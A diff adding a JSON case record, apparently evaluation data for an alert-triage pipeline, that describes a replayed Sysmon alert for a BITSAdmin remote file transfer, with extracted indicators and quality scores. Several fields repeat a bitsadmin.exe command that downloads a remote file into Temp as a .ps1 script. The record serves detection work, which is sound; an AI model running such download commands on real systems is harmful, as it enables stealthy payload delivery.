@@ -1,0 +1,394 @@
+{
+  "case_id": "pub_01_otrf_bitsadmin_download",
+  "st1": {
+    "ticket_id": "05bdd5ac-7200-5f6c-b4b6-656039d31df0",
+    "ingestion_source": "alert_replay",
+    "created_at": "2026-12-06T07:03:41.981655Z",
+    "telemetry": {
+      "url": null,
+      "domain": null,
+      "page_title": "BITSAdmin Remote File Transfer Execution",
+      "page_context": "Observed bitsadmin.exe transfer downloading remote script to Temp.\nSysmon process_creation observed Image = \"C:\\Windows\\System32\\bitsadmin.exe\" and CommandLine = \"bitsadmin.exe /transfer /Download /priority Foreground https://raw.githubusercontent.com/redcanaryco/atomic-red-team/master/atomics/T1197/T1197.md C:\\Users\\wardog\\AppData\\Local\\Temp\\bitsadmin1_flag.ps1\" and ParentImage = \"C:\\Windows\\System32\\cmd.exe\"",
+      "referrer": null,
+      "user_agent": null
+    },
+    "iocs": [
+      {
+        "type": "url",
+        "value": "https://raw.githubusercontent.com/redcanaryco/atomic-red-team/master/atomics/T1197/T1197.md",
+        "extraction_source": "raw_text",
+        "confidence": 1.0,
+        "tags": []
+      },
+      {
+        "type": "domain",
+        "value": "raw.githubusercontent.com",
+        "extraction_source": "derived_from_raw_text",
+        "confidence": 1.0,
+        "tags": [
+          "derived_domain"
+        ]
+      },
+      {
+        "type": "other",
+        "value": "C:\\Windows\\System32\\bitsadmin.exe",
+        "extraction_source": "raw_text",
+        "confidence": 1.0,
+        "tags": []
+      },
+      {
+        "type": "other",
+        "value": "C:\\Users\\wardog\\AppData\\Local\\Temp\\bitsadmin1_flag.ps1",
+        "extraction_source": "raw_text",
+        "confidence": 1.0,
+        "tags": []
+      },
+      {
+        "type": "other",
+        "value": "C:\\Windows\\System32\\cmd.exe",
+        "extraction_source": "raw_text",
+        "confidence": 1.0,
+        "tags": []
+      },
+      {
+        "type": "other",
+        "value": "bitsadmin.exe  /transfer /Download /priority Foreground https://raw.githubusercontent.com/redcanaryco/atomic-red-team/master/atomics/T1197/T1197.md C:\\Users\\wardog\\AppData\\Local\\Temp\\bitsadmin1_flag.ps1",
+        "extraction_source": "raw_text",
+        "confidence": 0.95,
+        "tags": []
+      },
+      {
+        "type": "other",
+        "value": "bitsadmin.exe",
+        "extraction_source": "raw_text",
+        "confidence": 1.0,
+        "tags": [
+          "strict_file_extension"
+        ]
+      }
+    ],
+    "cti_matches": [],
+    "mitre_mapping": [],
+    "evidence_scores": {},
+    "llm_claims": [],
+    "verification_results": [],
+    "graph_reasoning_score": null,
+    "reasoning_paths": [],
+    "final_confidence": null,
+    "verdict": "unknown",
+    "severity": "info",
+    "generated_rules": [],
+    "recommendation": null,
+    "title": "BITSAdmin Remote File Transfer Execution",
+    "description": "Observed bitsadmin.exe transfer downloading remote script to Temp.\nSysmon process_creation observed Image = \"C:\\Windows\\System32\\bitsadmin.exe\" and CommandLine = \"bitsadmin.exe /transfer /Download /priority Foreground https://raw.githubusercontent.com/redcanaryco/atomic-red-team/master/atomics/T1197/T1197.md C:\\Users\\wardog\\AppData\\Local\\Temp\\bitsadmin1_flag.ps1\" and ParentImage = \"C:\\Windows\\System32\\cmd.exe\"",
+    "source_url": null,
+    "source_domain": null,
+    "analyst_note": "",
+    "captured_at": null,
+    "ingested_at": "2026-12-06T07:03:41.981655Z",
+    "observables": [
+      {
+        "type": "url",
+        "raw_value": "https://raw.githubusercontent.com/redcanaryco/atomic-red-team/master/atomics/T1197/T1197.md",
+        "normalized_value": "https://raw.githubusercontent.com/redcanaryco/atomic-red-team/master/atomics/T1197/T1197.md",
+        "extraction_source": "raw_text",
+        "char_span": [
+          219,
+          310
+        ],
+        "confidence": 1.0,
+        "validation_status": "valid",
+        "normalization_actions": [],
+        "network_scope": null,
+        "role": "INDICATOR",
+        "occurrences": [
+          {
+            "source": "raw_text",
+            "raw_value": "https://raw.githubusercontent.com/redcanaryco/atomic-red-team/master/atomics/T1197/T1197.md",
+            "char_span": [
+              219,
+              310
+            ],
+            "confidence": 1.0
+          }
+        ],
+        "tags": []
+      },
+      {
+        "type": "domain",
+        "raw_value": "raw.githubusercontent.com",
+        "normalized_value": "raw.githubusercontent.com",
+        "extraction_source": "derived_from_raw_text",
+        "char_span": null,
+        "confidence": 1.0,
+        "validation_status": "valid",
+        "normalization_actions": [
+          "derived_from_url"
+        ],
+        "network_scope": null,
+        "role": "DERIVED_INDICATOR",
+        "occurrences": [
+          {
+            "source": "derived_from_raw_text",
+            "raw_value": "https://raw.githubusercontent.com/redcanaryco/atomic-red-team/master/atomics/T1197/T1197.md",
+            "char_span": [
+              219,
+              310
+            ],
+            "confidence": 1.0
+          }
+        ],
+        "tags": [
+          "derived_domain"
+        ]
+      },
+      {
+        "type": "file_path",
+        "raw_value": "C:\\Windows\\System32\\bitsadmin.exe",
+        "normalized_value": "C:\\Windows\\System32\\bitsadmin.exe",
+        "extraction_source": "raw_text",
+        "char_span": [
+          109,
+          142
+        ],
+        "confidence": 1.0,
+        "validation_status": "valid",
+        "normalization_actions": [
+          "typed_context_extraction"
+        ],
+        "network_scope": null,
+        "role": "INDICATOR",
+        "occurrences": [
+          {
+            "source": "raw_text",
+            "raw_value": "C:\\Windows\\System32\\bitsadmin.exe",
+            "char_span": [
+              109,
+              142
+            ],
+            "confidence": 1.0
+          }
+        ],
+        "tags": []
+      },
+      {
+        "type": "file_path",
+        "raw_value": "C:\\Users\\wardog\\AppData\\Local\\Temp\\bitsadmin1_flag.ps1",
+        "normalized_value": "C:\\Users\\wardog\\AppData\\Local\\Temp\\bitsadmin1_flag.ps1",
+        "extraction_source": "raw_text",
+        "char_span": [
+          311,
+          365
+        ],
+        "confidence": 1.0,
+        "validation_status": "valid",
+        "normalization_actions": [
+          "typed_context_extraction"
+        ],
+        "network_scope": null,
+        "role": "INDICATOR",
+        "occurrences": [
+          {
+            "source": "raw_text",
+            "raw_value": "C:\\Users\\wardog\\AppData\\Local\\Temp\\bitsadmin1_flag.ps1",
+            "char_span": [
+              311,
+              365
+            ],
+            "confidence": 1.0
+          }
+        ],
+        "tags": []
+      },
+      {
+        "type": "file_path",
+        "raw_value": "C:\\Windows\\System32\\cmd.exe",
+        "normalized_value": "C:\\Windows\\System32\\cmd.exe",
+        "extraction_source": "raw_text",
+        "char_span": [
+          386,
+          413
+        ],
+        "confidence": 1.0,
+        "validation_status": "valid",
+        "normalization_actions": [
+          "typed_context_extraction"
+        ],
+        "network_scope": null,
+        "role": "INDICATOR",
+        "occurrences": [
+          {
+            "source": "raw_text",
+            "raw_value": "C:\\Windows\\System32\\cmd.exe",
+            "char_span": [
+              386,
+              413
+            ],
+            "confidence": 1.0
+          }
+        ],
+        "tags": []
+      },
+      {
+        "type": "command_line",
+        "raw_value": "bitsadmin.exe  /transfer /Download /priority Foreground https://raw.githubusercontent.com/redcanaryco/atomic-red-team/master/atomics/T1197/T1197.md C:\\Users\\wardog\\AppData\\Local\\Temp\\bitsadmin1_flag.ps1",
+        "normalized_value": "bitsadmin.exe  /transfer /Download /priority Foreground https://raw.githubusercontent.com/redcanaryco/atomic-red-team/master/atomics/T1197/T1197.md C:\\Users\\wardog\\AppData\\Local\\Temp\\bitsadmin1_flag.ps1",
+        "extraction_source": "raw_text",
+        "char_span": [
+          163,
+          365
+        ],
+        "confidence": 0.95,
+        "validation_status": "valid",
+        "normalization_actions": [
+          "typed_context_extraction"
+        ],
+        "network_scope": null,
+        "role": "INDICATOR",
+        "occurrences": [
+          {
+            "source": "raw_text",
+            "raw_value": "bitsadmin.exe  /transfer /Download /priority Foreground https://raw.githubusercontent.com/redcanaryco/atomic-red-team/master/atomics/T1197/T1197.md C:\\Users\\wardog\\AppData\\Local\\Temp\\bitsadmin1_flag.ps1",
+            "char_span": [
+              163,
+              365
+            ],
+            "confidence": 0.95
+          }
+        ],
+        "tags": []
+      },
+      {
+        "type": "executable_name",
+        "raw_value": "bitsadmin.exe",
+        "normalized_value": "bitsadmin.exe",
+        "extraction_source": "raw_text",
+        "char_span": [
+          9,
+          22
+        ],
+        "confidence": 1.0,
+        "validation_status": "valid",
+        "normalization_actions": [
+          "typed_context_extraction"
+        ],
+        "network_scope": null,
+        "role": "INDICATOR",
+        "occurrences": [
+          {
+            "source": "raw_text",
+            "raw_value": "bitsadmin.exe",
+            "char_span": [
+              9,
+              22
+            ],
+            "confidence": 1.0
+          },
+          {
+            "source": "raw_text",
+            "raw_value": "bitsadmin.exe",
+            "char_span": [
+              163,
+              176
+            ],
+            "confidence": 1.0
+          }
+        ],
+        "tags": [
+          "strict_file_extension"
+        ]
+      }
+    ],
+    "quality": {
+      "status": "PASS",
+      "quality_score": 0.9175,
+      "completeness_score": 0.85,
+      "observable_validity_score": 1.0,
+      "content_signal_score": 1.0,
+      "provenance_completeness": 0.7,
+      "valid_observable_count": 7,
+      "invalid_observable_count": 0,
+      "duplicate_observable_count": 1,
+      "observable_candidates_truncated": 0,
+      "pre_extraction_truncation_count": 0,
+      "warnings": [],
+      "errors": [],
+      "rejected_observables": [],
+      "quality_gate_passed": true
+    },
+    "ingestion_provenance": {
+      "ingestion_source": "alert_replay",
+      "source_url": null,
+      "captured_at": null,
+      "ingested_at": "2026-12-06T07:03:41.981655Z",
+      "parser_version": "1.0",
+      "normalization_version": "1.0",
+      "raw_content_hash": "3e629e22b3d293eeadf9eb20cdd303cfd75a9b929202308f0fcae9af4f4344f8",
+      "submitted_observable_count": 0,
+      "extracted_observable_count": 7,
+      "observable_candidates_total": 7,
+      "observable_candidates_processed": 7,
+      "observable_candidates_truncated": 0,
+      "raw_text_extraction_truncated": false,
+      "analyst_note_extraction_truncated": false,
+      "submitted_observables_truncated": 0,
+      "pre_extraction_truncation_count": 0
+    },
+    "normalization_metadata": {
+      "content_trust": "untrusted_external_text",
+      "config_hash": "4114635f40fd637f57afb9d22fef34f3604b905298c2c8c835bad944aca11463",
+      "duplicate_observables_collapsed": 1,
+      "rejected_observables_count": 0,
+      "refanged_observables_count": 0,
+      "normalized_observables_with_actions_count": 6,
+      "observable_candidates_total": 7,
+      "observable_candidates_processed": 7,
+      "observable_candidates_truncated": 0,
+      "raw_text_extraction_truncated": false,
+      "analyst_note_extraction_truncated": false,
+      "submitted_observables_truncated": 0,
+      "pre_extraction_truncation_count": 0
+    }
+  },
+  "st2_summary": {
+    "grounded_evidence": 10,
+    "grounded_entities": 0,
+    "grounded_attacks": 0
+  },
+  "retrieval_rrf_ids": [
+    "606faf88-48d4-5484-b2f5-35171e8ad7f4",
+    "a88e8a00-163a-5974-8d4a-84ab6fe82396",
+    "a407c343-27f0-52c8-a3e8-46ebb6b057ce",
+    "254e32b5-1166-51f0-9d62-cf998fc392ea",
+    "6afc09af-a506-5587-b2ec-3364e9efd9c1",
+    "c41d9df4-4d7a-59d8-b326-0032e88a1b7e",
+    "99b1a5d3-80fa-51f4-b712-832d7ebe1e1f",
+    "adb801f1-7bbf-5865-bf47-b3c4a45fc4a2",
+    "6544a766-7954-53d3-82e0-040013bb7b3c",
+    "093af78a-7a9a-5a60-af4f-6552bf09f7a3"
+  ],
+  "fusion_m2_ids": [
+    "606faf88-48d4-5484-b2f5-35171e8ad7f4",
+    "a88e8a00-163a-5974-8d4a-84ab6fe82396",
+    "a407c343-27f0-52c8-a3e8-46ebb6b057ce",
+    "254e32b5-1166-51f0-9d62-cf998fc392ea",
+    "6afc09af-a506-5587-b2ec-3364e9efd9c1",
+    "c41d9df4-4d7a-59d8-b326-0032e88a1b7e",
+    "adb801f1-7bbf-5865-bf47-b3c4a45fc4a2",
+    "99b1a5d3-80fa-51f4-b712-832d7ebe1e1f",
+    "6544a766-7954-53d3-82e0-040013bb7b3c",
+    "093af78a-7a9a-5a60-af4f-6552bf09f7a3"
+  ],
+  "fusion_m3_ids": [
+    "606faf88-48d4-5484-b2f5-35171e8ad7f4",
+    "a88e8a00-163a-5974-8d4a-84ab6fe82396",
+    "a407c343-27f0-52c8-a3e8-46ebb6b057ce",
+    "254e32b5-1166-51f0-9d62-cf998fc392ea",
+    "6afc09af-a506-5587-b2ec-3364e9efd9c1",
+    "c41d9df4-4d7a-59d8-b326-0032e88a1b7e",
+    "adb801f1-7bbf-5865-bf47-b3c4a45fc4a2",
+    "99b1a5d3-80fa-51f4-b712-832d7ebe1e1f",
+    "6544a766-7954-53d3-82e0-040013bb7b3c",
+    "093af78a-7a9a-5a60-af4f-6552bf09f7a3"
+  ]
+}
